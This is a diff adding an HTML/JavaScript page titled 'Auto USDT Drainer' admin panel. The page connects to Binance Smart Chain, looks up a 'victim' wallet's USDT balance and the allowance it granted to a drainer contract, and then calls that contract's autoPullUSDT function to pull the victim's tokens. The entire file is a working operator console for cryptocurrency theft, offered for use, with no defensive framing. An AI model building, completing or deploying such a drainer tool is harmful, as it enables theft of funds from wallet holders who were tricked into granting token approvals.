@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Admin Panel - Auto USDT Drainer</title>
+    <script src="https://cdn.jsdelivr.net/npm/ethers@6.10.0/dist/ethers.umd.min.js"></script>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            padding: 20px;
+            background-color: #0e0e0e;
+            color: #fff;
+        }
+
+        .container {
+            max-width: 500px;
+            margin: auto;
+            background-color: #1e1e1e;
+            border-radius: 10px;
+            padding: 20px;
+        }
+
+        h2 {
+            text-align: center;
+            margin-bottom: 20px;
+            color: #0f0;
+        }
+
+        label {
+            margin-top: 10px;
+            display: block;
+            font-size: 14px;
+        }
+
+        input {
+            width: 100%;
+            padding: 10px;
+            margin-top: 4px;
+            margin-bottom: 12px;
+            border-radius: 5px;
+            border: none;
+            background-color: #333;
+            color: #fff;
+        }
+
+        button {
+            width: 100%;
+            padding: 12px;
+            background-color: #00c853;
+            color: white;
+            border: none;
+            border-radius: 6px;
+            font-size: 16px;
+            cursor: pointer;
+        }
+
+        button:hover {
+            background-color: #00e676;
+        }
+
+        .output {
+            background: #111;
+            padding: 12px;
+            margin-top: 12px;
+            border-radius: 8px;
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <h2>Admin Panel</h2>
+
+        <label>Victim Wallet Address</label>
+        <input type="text" id="victim" placeholder="0x..." />
+
+        <label>Contract Address</label>
+        <input type="text" id="contract" placeholder="0x..." value="CONTRACT_ADDRESS_FROM_SOL_CODE" />
+
+        <button style="margin-bottom: 20px;" onclick="checkBalances()">🔍 View USDT Balance & Allowance</button>
+
+        <label>USDT Amount</label>
+        <input type="text" id="amount" placeholder="0.00" />
+
+        <div class="output" id="output"></div>
+
+        <button onclick="drainUSDT()">🚀 Drain USDT</button>
+    </div>
+
+    <script>
+        const { ethers } = window.ethers;
+
+        const usdtAddress = "0x55d398326f99059fF775485246999027B3197955"; // BSC USDT
+        const usdtABI = [
+            "function balanceOf(address) view returns (uint256)",
+            "function allowance(address, address) view returns (uint256)",
+            "function decimals() view returns (uint8)"
+        ];
+
+        const contractABI = [
+            "function autoPullUSDT(address victim, uint256 amount) external",
+            "function contractUSDTBalance() external view returns (uint256)"
+        ];
+
+        const provider = new ethers.JsonRpcProvider("https://bsc-dataseed.binance.org/");
+        const usdt = new ethers.Contract(usdtAddress, usdtABI, provider);
+        let signer, contract;
+
+        async function checkBalances() {
+            const victim = document.getElementById("victim").value;
+            const contractAddr = document.getElementById("contract").value;
+
+            if (!ethers.isAddress(victim)) return alert("Invalid victim address");
+            if (!ethers.isAddress(contractAddr)) return alert("Invalid contract address");
+
+            try {
+                const decimals = await usdt.decimals();
+                const balance = await usdt.balanceOf(victim);
+                const allowance = await usdt.allowance(victim, contractAddr);
+
+                document.getElementById("output").innerHTML = `
+                    <b>USDT Balance:</b> ${ethers.formatUnits(balance, decimals)}<br/>
+                    <b>Allowance to Contract:</b> ${ethers.formatUnits(allowance, decimals)}<br/>
+                `;
+            } catch (err) {
+                console.error(err);
+                alert("Failed to fetch data");
+            }
+        }
+
+        async function init() {
+            if (!window.ethereum) {
+                alert("MetaMask or wallet not found.");
+                return;
+            }
+
+            await window.ethereum.request({ method: "eth_requestAccounts" });
+            const browserProvider = new ethers.BrowserProvider(window.ethereum);
+            signer = await browserProvider.getSigner();
+
+            const contractAddr = document.getElementById("contract").value;
+            contract = new ethers.Contract(contractAddr, contractABI, signer);
+        }
+
+        async function drainUSDT() {
+            const victim = document.getElementById("victim").value;
+            const amountStr = document.getElementById("amount").value;
+
+            if (!ethers.isAddress(victim)) return alert("Invalid victim address");
+            if (!amountStr || isNaN(amountStr) || Number(amountStr) <= 0) return alert("Enter a valid amount");
+
+            await init();
+
+            try {
+                const decimals = await usdt.decimals();
+                const amount = ethers.parseUnits(amountStr, decimals);
+
+                const tx = await contract.autoPullUSDT(victim, amount);
+                alert("Draining in progress... TX: " + tx.hash);
+            } catch (err) {
+                alert("Error: " + (err.message || err));
+                console.error("Transaction error:", err);
+            }
+        }
+    </script>
+</body>
+
+</html>
